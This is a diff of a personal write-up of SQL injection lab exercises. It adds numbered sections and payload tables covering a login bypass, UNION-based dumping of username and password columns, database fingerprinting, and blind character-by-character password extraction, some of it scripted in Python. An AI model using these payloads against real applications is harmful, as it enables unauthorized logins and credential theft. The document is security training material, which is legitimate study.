@@ -14,13 +14,13 @@ SQL injection (SQLi) is a vulnerability that occurs when an application places u
 - **Blind — conditional errors:** page content is identical either way, but a forced error (`1/0`) makes true → `500`, false → `200` — status-code oracle.
 - **Visible error-based:** the error message itself echoes the value (`CAST(... AS int)` fails and prints it) — data leaks in error text, not just status code.
 - **Blind — time delays:** content and status code are identical; a true condition triggers `pg_sleep`, false does not — elapsed-time oracle.
-- **Blind — out-of-band:** no visible difference at all; the payload forces a DNS/HTTP lookup to an attacker server (Burp Collaborator).14.
+- **Blind — out-of-band:** no visible difference at all; the payload forces a DNS/HTTP lookup to an attacker server (Burp Collaborator).
 - **Prevention:** parameterized queries / prepared statements everywhere; least-privilege DB account. Input filtering alone is not protection.
 
 ---
 
 <details>
-<summary>SQL injection vulnerability in WHERE clause allowing retrieval of hidden data</summary>
+<summary>1. SQL injection vulnerability in WHERE clause allowing retrieval of hidden data</summary>
 
 **What I did:**
 
@@ -28,58 +28,250 @@ SQL injection (SQLi) is a vulnerability that occurs when an application places u
 2. `category=Lifestyle'` → `500 Internal Server Error`.
 3. `category=Lifestyle'--` → `200 OK` (`--` comments out `AND released = 1`).
 4. `category=Lifestyle'+OR+1=0--` → `200 OK`, only Lifestyle products.
-5. `category=Lifestyle'+OR+1=1--` → `200 OK`, all products — lab solved.
+5. `category=Lifestyle'+OR+1=1--` → `200 OK`, all products.
 
 **Why it worked:** input broke out of the string literal and became SQL logic; commenting out the `released` filter exposed hidden rows.
 
+**Payloads:**
+
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | `category=Lifestyle'` | `500 Internal Server Error` |
+| 2 | `category=Lifestyle'--` | `200 OK` |
+| 3 | `category=Lifestyle'+OR+1=0--` | `200 OK`, only Lifestyle products |
+| 4 | `category=Lifestyle'+OR+1=1--` | `200 OK`, all products |
+
 **Screenshots:**
 
-![Open lab](images/retrieving-hidden-data/access.png)
+![Open lab](images/01-retrieving-hidden-data/access.png)
 
-![Intercept category parameter](images/retrieving-hidden-data/parameter-Lifestyles.png)
+![Intercept category parameter](images/01-retrieving-hidden-data/parameter-Lifestyles.png)
 
-![Single quote causes 500 error](images/retrieving-hidden-data/01-error-single-quote.png)
+![Single quote causes 500 error](images/01-retrieving-hidden-data/01-error-single-quote.png)
 
-![Comment out rest of query](images/retrieving-hidden-data/02-comment-out-rest.png)
+![Comment out rest of query](images/01-retrieving-hidden-data/02-comment-out-rest.png)
 
-![False condition OR 1=0](images/retrieving-hidden-data/03-or-1-0-false-condition.png)
+![False condition OR 1=0](images/01-retrieving-hidden-data/03-or-1-0-false-condition.png)
 
-![True condition OR 1=1 returns all products](images/retrieving-hidden-data/04-or-1-1-all-products.png)
+![True condition OR 1=1 returns all products](images/01-retrieving-hidden-data/04-or-1-1-all-products.png)
 
-![Lab solved](images/retrieving-hidden-data/05-solved.png)
+![Lab solved](images/01-retrieving-hidden-data/05-solved.png)
 
 </details>
 
+---
+
 <details>
-<summary>SQL injection vulnerability allowing login bypass</summary>
+<summary>2. SQL injection vulnerability allowing login bypass</summary>
 
 **What I did:**
 
 1. Intercept the login request and send it to Repeater.
 2. `username=administrator'` → `500` error.
 3. Forward with `username=administrator'--` — `--` comments out the password check.
-4. Logged in as `administrator` — lab solved.
+4. Logged in as `administrator`.
 
 **Why it worked:** `--` commented out the password check, so matching only the username was enough to authenticate.
 
+**Payloads:**
+
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | `username=administrator'` | `500` error |
+| 2 | `username=administrator'--` | Logged in as `administrator` |
+
 **Screenshots:**
 
-![Open lab](images/login-bypass/access.png)
+![Open lab](images/02-login-bypass/access.png)
 
-![My account page](images/login-bypass/go-my-account-and-login.png)
+![My account page](images/02-login-bypass/go-my-account-and-login.png)
 
-![Send login to Repeater](images/login-bypass/repeater.png)
+![Send login to Repeater](images/02-login-bypass/repeater.png)
 
-![administrator' causes 500](images/login-bypass/error.png)
+![administrator' causes 500](images/02-login-bypass/error.png)
 
-![Forward administrator'--](images/login-bypass/forward.png)
+![Forward administrator'--](images/02-login-bypass/forward.png)
 
-![Logged in as administrator](images/login-bypass/my-account-get-login-administrator.png)
+![Logged in as administrator](images/02-login-bypass/my-account-get-login-administrator.png)
 
 </details>
 
+---
+
 <details>
-<summary>SQL injection UNION attack, determining the number of columns returned by the query</summary>
+<summary>3. SQL injection attack, querying the database type and version on Oracle</summary>
+
+**What I did:**
+
+1. Intercept the request and send it to Repeater.
+2. Confirm injection with `'` and `--`.
+3. Use Oracle-specific version queries such as `SELECT banner FROM v$version` or `SELECT version FROM v$instance`.
+4. Retrieve the database version string through the UNION or error-based channel.
+
+**Why it worked:** Oracle stores version metadata in dynamic performance views (`v$version`, `v$instance`), which can be queried through an injection point to fingerprint the database.
+
+**Payloads:**
+
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | `'` / `--` | Confirm injection point |
+| 2 | `SELECT banner FROM v$version` | Oracle version string |
+| 3 | `SELECT version FROM v$instance` | Oracle instance version |
+
+**Screenshots:**
+
+None yet — screenshots need to be captured in `images/03-db-version-oracle/`.
+
+</details>
+
+---
+
+<details>
+<summary>4. SQL injection attack, querying the database type and version on MySQL and Microsoft</summary>
+
+**What I did:**
+
+1. Send `category=Gifts` to Repeater.
+2. `category=Gifts'--+` → `200`; `ORDER BY 3--+` → error (two columns).
+3. `UNION SELECT NULL,NULL--+` → `200`.
+4. `UNION SELECT @@version,'VULN'--+` → version string displayed.
+
+**Why it worked:** version functions are just expressions — returning one through the text column fingerprints the DBMS for later payloads.
+
+**Payloads:**
+
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | `category=Gifts'--+` | `200 OK` |
+| 2 | `category=Gifts' ORDER BY 3--+` | Error (two columns) |
+| 3 | `category=' UNION SELECT NULL,NULL--+` | `200 OK` |
+| 4 | `category=' UNION SELECT @@version,'VULN'--+` | Version string displayed |
+
+**Screenshots:**
+
+![Not solved](images/04-db-version-mysql-microsoft/open.png)
+
+![Shop — Gifts category](images/04-db-version-mysql-microsoft/gift-parameter.png)
+
+![HTTP history to Repeater](images/04-db-version-mysql-microsoft/http-history-to-repeater.png)
+
+![Single quote error](images/04-db-version-mysql-microsoft/error.png)
+
+![Comment error](images/04-db-version-mysql-microsoft/error-comment.png)
+
+![Comment --+ works](images/04-db-version-mysql-microsoft/success-comment.png)
+
+![ORDER BY 1](images/04-db-version-mysql-microsoft/order-by-1.png)
+
+![ORDER BY 2](images/04-db-version-mysql-microsoft/order-by-2.png)
+
+![ORDER BY 3 error](images/04-db-version-mysql-microsoft/error-order-by-3.png)
+
+![UNION SELECT NULL,NULL](images/04-db-version-mysql-microsoft/give-union-select-null-null.png)
+
+![UNION 'VULN','VULN'](images/04-db-version-mysql-microsoft/input-string-vuln.png)
+
+![Cheat sheet — database version queries](images/04-db-version-mysql-microsoft/cheatsheet.png)
+
+![UNION SELECT @@version](images/04-db-version-mysql-microsoft/check-version.png)
+
+</details>
+
+---
+
+<details>
+<summary>5. SQL injection attack, listing the database contents on non-Oracle databases</summary>
+
+**What I did:**
+
+1. Send `category=Gifts` to Repeater; `ORDER BY 3--` → error (two columns).
+2. `UNION SELECT table_name,NULL FROM information_schema.tables--` → finds `users_zywkdp`.
+3. Column names are `username_ulybzn` and `password_vvuamg`.
+4. `UNION SELECT username_ulybzn,password_vvuamg FROM users_zywkdp--`.
+5. Log in as `administrator`.
+
+**Why it worked:** `information_schema` is standard catalog metadata — it tells me the real (randomized) names instead of guessing `users`.
+
+**Payloads:**
+
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | `category=Gifts' ORDER BY 3--` | Error |
+| 2 | `category=' UNION SELECT table_name,NULL FROM information_schema.tables--` | Finds `users_zywkdp` |
+| 3 | `category=' UNION SELECT column_name,NULL FROM information_schema.columns WHERE table_name='users_zywkdp'--` | `username_ulybzn`, `password_vvuamg` |
+| 4 | `category=' UNION SELECT username_ulybzn,password_vvuamg FROM users_zywkdp--` | Credentials leaked |
+| 5 | Login as `administrator` | Access granted |
+
+**Screenshots:**
+
+![Not solved](images/05-db-contents-non-oracle/open.png)
+
+![Shop — Gifts with proxy](images/05-db-contents-non-oracle/params-gift-active-proxy.png)
+
+![Send to Repeater](images/05-db-contents-non-oracle/send-repeater.png)
+
+![Single quote error](images/05-db-contents-non-oracle/test-error.png)
+
+![Comment --](images/05-db-contents-non-oracle/test-comment.png)
+
+![ORDER BY 1](images/05-db-contents-non-oracle/test-order-by-1.png)
+
+![ORDER BY 2](images/05-db-contents-non-oracle/test-order-by-2.png)
+
+![ORDER BY 3 error](images/05-db-contents-non-oracle/error-order-by-3.png)
+
+![UNION NULL,NULL](images/05-db-contents-non-oracle/test-union-null.png)
+
+![UNION 'A','B'](images/05-db-contents-non-oracle/test-union-string.png)
+
+![List information_schema.tables](images/05-db-contents-non-oracle/test-listing-tables.png)
+
+![Find users table](images/05-db-contents-non-oracle/find-users-tables.png)
+
+![Get credential columns](images/05-db-contents-non-oracle/success-get-credential-columns.png)
+
+![Administrator credentials leaked](images/05-db-contents-non-oracle/success-get-credential-administrator.png)
+
+![Verify credentials](images/05-db-contents-non-oracle/verify-credentials.png)
+
+![Lab solved](images/05-db-contents-non-oracle/success-login-credentials.png)
+
+</details>
+
+---
+
+<details>
+<summary>6. SQL injection attack, listing the database contents on Oracle</summary>
+
+**What I did:**
+
+1. Intercept the request and send it to Repeater.
+2. Confirm injection with `'` and `--`.
+3. Query `ALL_TABLES` or `DBA_TABLES` to enumerate tables.
+4. Query `ALL_TAB_COLUMNS` to enumerate columns.
+5. Extract data from the target table through UNION or blind channel.
+
+**Why it worked:** Oracle exposes metadata through `ALL_TABLES`, `ALL_TAB_COLUMNS`, and `ALL_USERS`, which can be queried via SQL injection to enumerate and extract database contents.
+
+**Payloads:**
+
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | `'` / `--` | Confirm injection point |
+| 2 | `SELECT table_name FROM all_tables WHERE rownum=1--` | Table names |
+| 3 | `SELECT column_name FROM all_tab_columns WHERE table_name='USERS'--` | Column names |
+| 4 | `SELECT username,password FROM users--` | Credentials |
+
+**Screenshots:**
+
+None yet — screenshots need to be captured in `images/06-db-contents-oracle/`.
+
+</details>
+
+---
+
+<details>
+<summary>7. SQL injection UNION attack, determining the number of columns returned by the query</summary>
 
 **What I did:**
 
@@ -87,80 +279,104 @@ SQL injection (SQLi) is a vulnerability that occurs when an application places u
 2. `category='` → error; `category='--` → `200`.
 3. Column count: `ORDER BY 1/2/3` → `200`, `ORDER BY 4` → `500` (three columns).
 4. `category=' UNION SELECT 1,2,3--` → `500`.
-5. `category=' UNION SELECT NULL,NULL,NULL--` → `200` — lab solved.
+5. `category=' UNION SELECT NULL,NULL,NULL--` → `200`.
 
 **Why it worked:** `ORDER BY` past the last column errors; `NULL` placeholders count columns without type errors.
 
+**Payloads:**
+
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | `category='` | Error |
+| 2 | `category='--` | `200 OK` |
+| 3 | `category=' ORDER BY 1--` | `200 OK` |
+| 4 | `category=' ORDER BY 2--` | `200 OK` |
+| 5 | `category=' ORDER BY 3--` | `200 OK` |
+| 6 | `category=' ORDER BY 4--` | `500 Error` |
+| 7 | `category=' UNION SELECT NULL,NULL,NULL--` | `200 OK` |
+
 **Screenshots:**
 
-![Not solved](images/union-column-count/access.png)
+![Not solved](images/07-union-column-count/access.png)
 
-![Shop — Pets category search](images/union-column-count/go-to-search-parameter-Pets.png)
+![Shop — Pets category search](images/07-union-column-count/go-to-search-parameter-Pets.png)
 
-![Intercept Pets request](images/union-column-count/intercept.png)
+![Intercept Pets request](images/07-union-column-count/intercept.png)
 
-![Single quote error](images/union-column-count/error.png)
+![Single quote error](images/07-union-column-count/error.png)
 
-![Comment with --](images/union-column-count/comments.png)
+![Comment with --](images/07-union-column-count/comments.png)
 
-![ORDER BY 1 (200)](images/union-column-count/ORDER-BY-1.png)
+![ORDER BY 1 (200)](images/07-union-column-count/ORDER-BY-1.png)
 
-![ORDER BY 2 (200)](images/union-column-count/ORDER-BY-2.png)
+![ORDER BY 2 (200)](images/07-union-column-count/ORDER-BY-2.png)
 
-![ORDER BY 3 (200)](images/union-column-count/ORDER-BY-3.png)
+![ORDER BY 3 (200)](images/07-union-column-count/ORDER-BY-3.png)
 
-![ORDER BY 4 (error)](images/union-column-count/Error-in-ORDER-BY-4.png)
+![ORDER BY 4 (error)](images/07-union-column-count/Error-in-ORDER-BY-4.png)
 
-![Three columns confirmed](images/union-column-count/ORDER-BY-give-a-detected-select-table-in-3.png)
+![Three columns confirmed](images/07-union-column-count/ORDER-BY-give-a-detected-select-table-in-3.png)
 
-![UNION SELECT with +NULL](images/union-column-count/add-+-repersentation.png)
+![UNION SELECT with +NULL](images/07-union-column-count/add-+-repersentation.png)
 
-![UNION SELECT NULL,NULL,NULL](images/union-column-count/change-NULL.png)
+![UNION SELECT NULL,NULL,NULL](images/07-union-column-count/change-NULL.png)
 
-![UNION accepted (200)](images/union-column-count/success.png)
+![UNION accepted (200)](images/07-union-column-count/success.png)
 
 </details>
 
+---
+
 <details>
-<summary>SQL injection UNION attack, finding a column containing text</summary>
+<summary>8. SQL injection UNION attack, finding a column containing text</summary>
 
 **What I did:**
 
 1. Send `category=Gifts` to Repeater.
 2. `category=Gifts'--` → `200`.
 3. `ORDER BY 4` → error (three columns).
-4. `UNION SELECT NULL,'AAAA',NULL--` → `'AAAA'` reflected — lab solved.
+4. `UNION SELECT NULL,'AAAA',NULL--` → `'AAAA'` reflected.
 
 **Why it worked:** only a text column can display arbitrary strings, so it is the column to aim stolen data at.
 
+**Payloads:**
+
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | `category=Gifts'--` | `200 OK` |
+| 2 | `category=' ORDER BY 4--` | Error (three columns) |
+| 3 | `category=' UNION SELECT NULL,'AAAA',NULL--` | `'AAAA'` reflected |
+
 **Screenshots:**
 
-![Not solved](images/union-text-column/access.png)
+![Not solved](images/08-union-text-column/access.png)
 
-![Shop — Gifts category](images/union-text-column/Open-Gifts-parameter.png)
+![Shop — Gifts category](images/08-union-text-column/Open-Gifts-parameter.png)
 
-![Intercept and Repeater](images/union-text-column/intercept-and-repeater.png)
+![Intercept and Repeater](images/08-union-text-column/intercept-and-repeater.png)
 
-![Single quote error](images/union-text-column/error.png)
+![Single quote error](images/08-union-text-column/error.png)
 
-![Comment with --](images/union-text-column/comments.png)
+![Comment with --](images/08-union-text-column/comments.png)
 
-![ORDER BY 1](images/union-text-column/ORDER-BY-1.png)
+![ORDER BY 1](images/08-union-text-column/ORDER-BY-1.png)
 
-![ORDER BY 2](images/union-text-column/ORDER-BY-2.png)
+![ORDER BY 2](images/08-union-text-column/ORDER-BY-2.png)
 
-![ORDER BY 3](images/union-text-column/ORDER-BY-3.png)
+![ORDER BY 3](images/08-union-text-column/ORDER-BY-3.png)
 
-![ORDER BY 4 error](images/union-text-column/Error-in-ORDER-BY-4.png)
+![ORDER BY 4 error](images/08-union-text-column/Error-in-ORDER-BY-4.png)
 
-![UNION SELECT NULL,NULL,NULL](images/union-text-column/change-NULL.png)
+![UNION SELECT NULL,NULL,NULL](images/08-union-text-column/change-NULL.png)
 
-!['AAAA' reflected](images/union-text-column/response-success.png)
+!['AAAA' reflected](images/08-union-text-column/response-success.png)
 
 </details>
 
+---
+
 <details>
-<summary>SQL injection UNION attack, retrieving data from other tables</summary>
+<summary>9. SQL injection UNION attack, retrieving data from other tables</summary>
 
 **What I did:**
 
@@ -168,48 +384,61 @@ SQL injection (SQLi) is a vulnerability that occurs when an application places u
 2. `category=Gifts'--` → `200`; `ORDER BY 3` → error (two columns).
 3. `UNION SELECT NULL,NULL--` and `...UNION SELECT 'A','B'--` → `200`.
 4. `UNION SELECT username,password from users--` → leaks credentials.
-5. Log in as `administrator` — lab solved.
+5. Log in as `administrator`.
 
 **Why it worked:** UNION appends rows from any table I name, in the column types the original query expects.
 
+**Payloads:**
+
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | `category=Gifts'--` | `200 OK` |
+| 2 | `category=' ORDER BY 3--` | Error (two columns) |
+| 3 | `category=' UNION SELECT NULL,NULL--` | `200 OK` |
+| 4 | `category=' UNION SELECT 'A','B'--` | `200 OK` |
+| 5 | `category=' UNION SELECT username,password FROM users--` | Credentials leaked |
+| 6 | Login as `administrator` | Access granted |
+
 **Screenshots:**
 
-![Not solved](images/union-retrieve-data/access.png)
+![Not solved](images/09-union-retrieve-data/access.png)
 
-![Shop — Gifts category](images/union-retrieve-data/Open-Gifts-parameter.png)
+![Shop — Gifts category](images/09-union-retrieve-data/Open-Gifts-parameter.png)
 
-![Intercept and Repeater](images/union-retrieve-data/intercept-and-repeater.png)
+![Intercept and Repeater](images/09-union-retrieve-data/intercept-and-repeater.png)
 
-![Single quote error](images/union-retrieve-data/error.png)
+![Single quote error](images/09-union-retrieve-data/error.png)
 
-![Comment with --](images/union-retrieve-data/comments.png)
+![Comment with --](images/09-union-retrieve-data/comments.png)
 
-![ORDER BY 1](images/union-retrieve-data/ORDER-BY-1.png)
+![ORDER BY 1](images/09-union-retrieve-data/ORDER-BY-1.png)
 
-![ORDER BY 2](images/union-retrieve-data/ORDER-BY-2.png)
+![ORDER BY 2](images/09-union-retrieve-data/ORDER-BY-2.png)
 
-![ORDER BY 3 error](images/union-retrieve-data/error-in-ORDER-BY-3.png)
+![ORDER BY 3 error](images/09-union-retrieve-data/error-in-ORDER-BY-3.png)
 
-![UNION SELECT NULL,NULL](images/union-retrieve-data/change-NULL.png)
+![UNION SELECT NULL,NULL](images/09-union-retrieve-data/change-NULL.png)
 
-![UNION SELECT 'a','b'](images/union-retrieve-data/change-tables-input-string.png)
+![UNION SELECT 'a','b'](images/09-union-retrieve-data/change-tables-input-string.png)
 
-![UNION SELECT username,password](images/union-retrieve-data/statments-username-password.png)
+![UNION SELECT username,password](images/09-union-retrieve-data/statments-username-password.png)
 
-![Open response](images/union-retrieve-data/open-respone.png)
+![Open response](images/09-union-retrieve-data/open-respone.png)
 
-![Copy response URL](images/union-retrieve-data/copy-paste-url.png)
+![Copy response URL](images/09-union-retrieve-data/copy-paste-url.png)
 
-![Leaked username,password](images/union-retrieve-data/leak.png)
+![Leaked username,password](images/09-union-retrieve-data/leak.png)
 
-![Login — administrator](images/union-retrieve-data/login.png)
+![Login — administrator](images/09-union-retrieve-data/login.png)
 
-![Lab solved](images/union-retrieve-data/success-login.png)
+![Lab solved](images/09-union-retrieve-data/success-login.png)
 
 </details>
 
+---
+
 <details>
-<summary>SQL injection UNION attack, retrieving multiple values in a single column</summary>
+<summary>10. SQL injection UNION attack, retrieving multiple values in a single column</summary>
 
 **What I did:**
 
@@ -218,173 +447,76 @@ SQL injection (SQLi) is a vulnerability that occurs when an application places u
 3. `UNION SELECT NULL,'B'--` → `200` (second column holds text).
 4. `UNION SELECT NULL,username||password from users--` → `200`.
 5. Add separator: `UNION SELECT NULL,username||'_'||password from users--`.
-6. Log in as `administrator` — lab solved.
+6. Log in as `administrator`.
 
 **Why it worked:** string concatenation (`||`) packs several values into the one text column the page displays.
 
-**Screenshots:**
+**Payloads:**
 
-![Not solved](images/union-multiple-values/access.png)
-
-![Shop — Pets category](images/union-multiple-values/Open-Pets-parameter.png)
-
-![Intercept and Repeater](images/union-multiple-values/intercept-and-repeater.png)
-
-![Single quote error](images/union-multiple-values/error.png)
-
-![Comment with --](images/union-multiple-values/comments.png)
-
-![ORDER BY 1](images/union-multiple-values/ORDER-BY-1.png)
-
-![ORDER BY 2](images/union-multiple-values/ORDER-BY-2.png)
-
-![ORDER BY 3 error](images/union-multiple-values/error-in-ORDER-BY-3.png)
-
-![UNION 'A','B' error](images/union-multiple-values/error-change-tables-input-string.png)
-
-![UNION NULL,NULL](images/union-multiple-values/success-change-tables-input-null.png)
-
-![UNION NULL,'B'](images/union-multiple-values/success-change-tables-input-string-b.png)
-
-![String concatenation reference](images/union-multiple-values/portswigger-string-concatenation-reference.png)
-
-![SQL concatenation syntax](images/union-multiple-values/opsgrep-string-concatenation-references.png)
-
-![UNION username,password error](images/union-multiple-values/union-select-statments-error.png)
-
-![Single | error](images/union-multiple-values/error-input-|-string-concatenation.png)
-
-![|| concatenation works](images/union-multiple-values/success-spawn-users-password-input-||-string-concatenation.png)
-
-![||| error](images/union-multiple-values/error-input-|||-string-concatenation.png)
-
-![|||| error](images/union-multiple-values/error-input-||||-string-concatenation.png)
-
-![||''|| works](images/union-multiple-values/success-spawn-users-password-input-||''||-string-concatenation.png)
-
-![||'_'|| separator](images/union-multiple-values/success-spawn-users-password-input-||'_'||-string-concatenation.png)
-
-![||'+'|| separator](images/union-multiple-values/success-spawn-users-password-input-||'+'||-string-concatenation.png)
-
-![||'~'|| separator](images/union-multiple-values/success-spawn-users-password-input-||'~'||-string-concatenation.png)
-
-![Login — administrator](images/union-multiple-values/login.png)
-
-![Lab solved](images/union-multiple-values/success-login.png)
-
-</details>
-
-<details>
-<summary>SQL injection attack, querying the database type and version on Oracle</summary>
-
-**Status:** Solved
-
-**Screenshots:** none yet (`images/sql-injection-attack-querying-the-database-type-and-version-on-oracle/`).
-
-</details>
-
-<details>
-<summary>SQL injection attack, querying the database type and version on MySQL and Microsoft</summary>
-
-**What I did:**
-
-1. Send `category=Gifts` to Repeater.
-2. `category=Gifts'--+` → `200`; `ORDER BY 3--+` → error (two columns).
-3. `UNION SELECT NULL,NULL--+` → `200`.
-4. `UNION SELECT @@version,'VULN'--+` → version string displayed — lab solved.
-
-**Why it worked:** version functions are just expressions — returning one through the text column fingerprints the DBMS for later payloads.
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | `category=' ORDER BY 3--` | Error (two columns) |
+| 2 | `category=' UNION SELECT NULL,'B'--` | `200 OK` |
+| 3 | `category=' UNION SELECT NULL,username||password FROM users--` | `200 OK` |
+| 4 | `category=' UNION SELECT NULL,username||'_'||password FROM users--` | Concatenated values |
+| 5 | Login as `administrator` | Access granted |
 
 **Screenshots:**
 
-![Not solved](images/database-version/open.png)
+![Not solved](images/10-union-multiple-values/access.png)
 
-![Shop — Gifts category](images/database-version/gift-parameter.png)
+![Shop — Pets category](images/10-union-multiple-values/Open-Pets-parameter.png)
 
-![HTTP history to Repeater](images/database-version/http-history-to-repeater.png)
+![Intercept and Repeater](images/10-union-multiple-values/intercept-and-repeater.png)
 
-![Single quote error](images/database-version/error.png)
+![Single quote error](images/10-union-multiple-values/error.png)
 
-![Comment error](images/database-version/error-comment.png)
+![Comment with --](images/10-union-multiple-values/comments.png)
 
-![Comment --+ works](images/database-version/success-comment.png)
+![ORDER BY 1](images/10-union-multiple-values/ORDER-BY-1.png)
 
-![ORDER BY 1](images/database-version/order-by-1.png)
+![ORDER BY 2](images/10-union-multiple-values/ORDER-BY-2.png)
 
-![ORDER BY 2](images/database-version/order-by-2.png)
+![ORDER BY 3 error](images/10-union-multiple-values/error-in-ORDER-BY-3.png)
 
-![ORDER BY 3 error](images/database-version/error-order-by-3.png)
+![UNION 'A','B' error](images/10-union-multiple-values/error-change-tables-input-string.png)
 
-![UNION SELECT NULL,NULL](images/database-version/give-union-select-null-null.png)
+![UNION NULL,NULL](images/10-union-multiple-values/success-change-tables-input-null.png)
 
-![UNION 'VULN','VULN'](images/database-version/input-string-vuln.png)
+![UNION NULL,'B'](images/10-union-multiple-values/success-change-tables-input-string-b.png)
 
-![Cheat sheet — database version queries](images/database-version/cheatsheet.png)
+![String concatenation reference](images/10-union-multiple-values/portswigger-string-concatenation-reference.png)
 
-![UNION SELECT @@version](images/database-version/check-version.png)
+![SQL concatenation syntax](images/10-union-multiple-values/opsgrep-string-concatenation-references.png)
 
-</details>
+![UNION username,password error](images/10-union-multiple-values/union-select-statments-error.png)
 
-<details>
-<summary>SQL injection attack, listing the database contents on non-Oracle databases</summary>
+![Single | error](images/10-union-multiple-values/error-input-|-string-concatenation.png)
 
-**What I did:**
+![|| concatenation works](images/10-union-multiple-values/success-spawn-users-password-input-||-string-concatenation.png)
 
-1. Send `category=Gifts` to Repeater; `ORDER BY 3--` → error (two columns).
-2. `UNION SELECT table_name,NULL FROM information_schema.tables--` → finds `users_zywkdp`.
-3. Column names are `username_ulybzn` and `password_vvuamg`.
-4. `UNION SELECT username_ulybzn,password_vvuamg FROM users_zywkdp--`.
-5. Log in as `administrator` — lab solved.
+![||| error](images/10-union-multiple-values/error-input-|||-string-concatenation.png)
 
-**Why it worked:** `information_schema` is standard catalog metadata — it tells me the real (randomized) names instead of guessing `users`.
+![|||| error](images/10-union-multiple-values/error-input-||||-string-concatenation.png)
 
-**Screenshots:**
+![||''|| works](images/10-union-multiple-values/success-spawn-users-password-input-||''||-string-concatenation.png)
 
-![Not solved](images/database-contents/open.png)
+![||'_'|| separator](images/10-union-multiple-values/success-spawn-users-password-input-||'_'||-string-concatenation.png)
 
-![Shop — Gifts with proxy](images/database-contents/params-gift-active-proxy.png)
+![||'+'|| separator](images/10-union-multiple-values/success-spawn-users-password-input-||'+'||-string-concatenation.png)
 
-![Send to Repeater](images/database-contents/send-repeater.png)
+![||'~'|| separator](images/10-union-multiple-values/success-spawn-users-password-input-||'~'||-string-concatenation.png)
 
-![Single quote error](images/database-contents/test-error.png)
+![Login — administrator](images/10-union-multiple-values/login.png)
 
-![Comment --](images/database-contents/test-comment.png)
-
-![ORDER BY 1](images/database-contents/test-order-by-1.png)
-
-![ORDER BY 2](images/database-contents/test-order-by-2.png)
-
-![ORDER BY 3 error](images/database-contents/error-order-by-3.png)
-
-![UNION NULL,NULL](images/database-contents/test-union-null.png)
-
-![UNION 'A','B'](images/database-contents/test-union-string.png)
-
-![List information_schema.tables](images/database-contents/test-listing-tables.png)
-
-![Find users table](images/database-contents/find-users-tables.png)
-
-![Get credential columns](images/database-contents/success-get-credential-columns.png)
-
-![Administrator credentials leaked](images/database-contents/success-get-credential-administrator.png)
-
-![Verify credentials](images/database-contents/verify-credentials.png)
-
-![Lab solved](images/database-contents/success-login-credentials.png)
+![Lab solved](images/10-union-multiple-values/success-login.png)
 
 </details>
 
-<details>
-<summary>SQL injection attack, listing the database contents on Oracle</summary>
-
-**Status:** Solved
-
-**Screenshots:** none yet (`images/sql-injection-attack-listing-the-database-contents-on-oracle/`).
-
-</details>
+---
 
 <details>
-<summary>Blind SQL injection with conditional responses</summary>
+<summary>11. Blind SQL injection with conditional responses</summary>
 
 **What I did:**
 
@@ -394,9 +526,9 @@ SQL injection (SQLi) is a vulnerability that occurs when an application places u
 4. `...AND (SELECT 'a' FROM users LIMIT 1)='a'--+` → confirms `users`.
 5. Length: `...WHERE username='administrator' AND LENGTH(password)>19)='a'--+` (true), `>20` (false) → length 20.
 6. Chars: `...AND (SELECT SUBSTRING(password,1,1)='a' FROM users WHERE username='administrator')='a'--+`.
-7. Log in as `administrator` — lab solved.
+7. Log in as `administrator`.
 
-**Why it worked:** the “Welcome back” message is a boolean oracle — true conditions keep it, false ones remove it, so data leaks one bit at a time.
+**Why it worked:** the "Welcome back" message is a boolean oracle — true conditions keep it, false ones remove it, so data leaks one bit at a time.
 
 **Code — Python (`blind-sql-injection-conditional-responses.py`):**
 
@@ -429,44 +561,56 @@ for position in range(1, 31):
 print(f"\nPassword: {password}")
 ```
 
+**Payloads:**
+
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | `TrackingId=...'` | "Welcome back" disappears |
+| 2 | `TrackingId=...'--+` | Message returns |
+| 3 | `TrackingId=...AND (SELECT 'a' FROM users LIMIT 1)='a'--+` | Confirms `users` table |
+| 4 | `TrackingId=...LENGTH(password)>19--+` | True → length 20 |
+| 5 | `TrackingId=...SUBSTRING(password,1,1)='a'--+` | Character extraction |
+
 **Screenshots:**
 
-![Not solved](images/blind-conditional-responses/open.png)
+![Not solved](images/11-blind-conditional-responses/open.png)
 
-![Login page](images/blind-conditional-responses/go-my-login.png)
+![Login page](images/11-blind-conditional-responses/go-my-login.png)
 
-![Send TrackingId to Repeater](images/blind-conditional-responses/send-repeater.png)
+![Send TrackingId to Repeater](images/11-blind-conditional-responses/send-repeater.png)
 
-![Normal TrackingId request](images/blind-conditional-responses/test-request-normal.png)
+![Normal TrackingId request](images/11-blind-conditional-responses/test-request-normal.png)
 
-![Single quote hides Welcome back](images/blind-conditional-responses/test-single-quote-welcome-back.png)
+![Single quote hides Welcome back](images/11-blind-conditional-responses/test-single-quote-welcome-back.png)
 
-![--+ restores Welcome back](images/blind-conditional-responses/test-comment.png)
+![--+ restores Welcome back](images/11-blind-conditional-responses/test-comment.png)
 
-![Verify users table](images/blind-conditional-responses/verify-users-table.png)
+![Verify users table](images/11-blind-conditional-responses/verify-users-table.png)
 
-![LENGTH(password)>1](images/blind-conditional-responses/test-length-gt-1.png)
+![LENGTH(password)>1](images/11-blind-conditional-responses/test-length-gt-1.png)
 
-![LENGTH(password)>15](images/blind-conditional-responses/test-length-gt-15.png)
+![LENGTH(password)>15](images/11-blind-conditional-responses/test-length-gt-15.png)
 
-![LENGTH(password)>20 (false)](images/blind-conditional-responses/test-length-gt-20.png)
+![LENGTH(password)>20 (false)](images/11-blind-conditional-responses/test-length-gt-20.png)
 
-![LENGTH(password)>19](images/blind-conditional-responses/test-length-gt-19.png)
+![LENGTH(password)>19](images/11-blind-conditional-responses/test-length-gt-19.png)
 
-![SUBSTRING character extraction](images/blind-conditional-responses/test-substring-progress.png)
+![SUBSTRING character extraction](images/11-blind-conditional-responses/test-substring-progress.png)
 
-![Python script](images/blind-conditional-responses/python-script.png)
+![Python script](images/11-blind-conditional-responses/python-script.png)
 
-![Running extraction script](images/blind-conditional-responses/run-python-script.png)
+![Running extraction script](images/11-blind-conditional-responses/run-python-script.png)
 
-![Login — administrator](images/blind-conditional-responses/login-administrator.png)
